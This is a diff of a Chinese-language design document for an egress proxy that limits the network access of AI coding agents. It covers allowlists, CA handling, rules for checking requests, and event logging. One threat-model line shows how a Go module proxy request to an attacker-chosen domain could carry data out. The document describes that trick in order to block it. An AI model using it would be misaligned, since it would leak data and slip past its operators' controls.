@@ -529,7 +529,7 @@
 - **只能讀就關掉了上傳這條路**：npm、PyPI、NuGet 收到 `GET` 都不會替你去連別的伺服器。
 - **Go 的例外**：模組代理會替你去任何網域抓模組。要求 `proxy.golang.org/<攻擊者的網域>/<資料>/@v/list`，等於叫它把資料送到攻擊者的伺服器。所以模組路徑的網域也要在名單上：
   - 預設是常見的程式碼託管網域（`github.com`、`golang.org`、`google.golang.org`、`gopkg.in` 等）。
-  - 加上整合分支 `go.sum` 裡已經用到的網域。這份從主機上的整合分支讀，不從 agent 改過的 worktree 讀。
+  - 加上專案 `go.sum` 裡已經用到的網域。這份從主機上專案自己的那份讀，不從 agent 的 worktree 讀，所以 agent 在 `go.sum` 加東西不會放寬它連得到的地方。
   - 其他的寫在設定。
 - **專案自己的套件來源**（私有 registry）：在設定加網域，一樣只放行 `GET`、`HEAD`，不代填認證（需要認證的私有來源，3.3 之後再說）。
 
@@ -570,6 +570,36 @@
   - 拿掉所有 Linux 權限，加 `no-new-privileges`，根目錄唯讀，限制資源。
   - 開完容器以 `docker inspect` 核對真的是這樣，不是就不派工。
   - `awkit doctor` 檢查 Docker 是否低於修好已知逃逸漏洞的版本。
+- 專案自己的套件來源與 Go 模組網域的設定鍵：等 3.3 容器真的用到時一起加，以免出現寫了卻沒有作用的設定（與 1.2 同一個原則）。在那之前由 `awkit guard egress serve` 的 `--source`、`--module-host` 給。
+
+實作（3.2a，`internal/egress`、`awkit guard egress serve`）：
+
+- **CA**：一個檔案 `ca.pem` 裝憑證與私鑰（只有使用者讀得到）。給容器的是 `CertPEM`，只有憑證。
+  - 兩個 awkit 同時新建時各留各的；每個程序給自己的容器的，都是自己簽章用的那把的憑證，所以不會對不上。
+  - 剩不到 30 天就換一把新的。CA 效期 5 年；每個網域的憑證在記憶體裡簽，效期 24 小時，剩不到 1 小時就重簽。
+- **一個工作階段（Session）＝一次派工的監聽埠**：`Open` 開、`Close` 關。`Close` 會結束還開著的通道，等每條都寫完事件才回來。
+- **請求怎麼判**（`Rule.check`，依序）：
+  1. CLI 自己發的背景請求，一律擋，但不記判定。
+  2. WebSocket。
+  3. 方法。
+  4. 路徑：有限定路徑的規則，路徑必須是「乾淨」的（沒有 `.`、`..` 段、空段、跳脫的斜線或點），而且要在允許的路徑底下，以整段比對。
+  5. Go 模組的網域。
+
+  通道裡請求的 `Host` 也必須是通道的網域。
+- **實跑時發現、這次定下的：**
+  - Claude Code 不設 `ANTHROPIC_BASE_URL`、直接走 proxy 時，訂閱帳號會自己去 `api.anthropic.com` 查 `GET /api/claude_code/settings` 與 `/api/claude_code/policy_limits`（組織的設定與用量限制）。
+    - 這兩個當背景請求擋下：別處來的設定會改變角色允許的事。
+    - 擋下之後 Claude Code 照樣繼續到 `/v1/messages`。
+  - Windows 的 curl（Schannel）會要求查憑證撤銷，proxy 自己簽的憑證沒有撤銷資訊，所以失敗。容器裡的 Linux 工具不查，只影響在 Windows 上手動測試，要加 `--ssl-no-revoke`。
+- **事件與判定**：
+  - 每條連線結束時寫一筆。被擋的請求列前 20 筆，其餘計數。
+  - 同一次派工裡同一條規則、同一個網域、同一個請求只記一筆判定。
+  - 少了登入不是 agent 做的事：回 401、說明要 `awkit login`，不記判定。
+  - 沒有事件串流的程序（`serve`）寫到專案的 `.ai/state/events/egress.jsonl`，這個檔與 engine、guard、agent 的一樣，在 `awkit events` 裡跟著那一輪一起讀。
+- **`awkit guard egress serve`**：設計裡沒有的指令，用來單獨跑 proxy、做實測。
+  - 依角色與 backend 開一個工作階段，從專案設定讀語言、從專案自己的 `go.sum` 讀模組網域。
+  - 把 CA 的憑證寫在 CA 旁邊的 `ca-cert.pem`。每條連線結束就印一行。
+  - 3.2a 還沒有登入，所以要登入的請求一律被擋。
 
 ### 5.9 指令通道
 
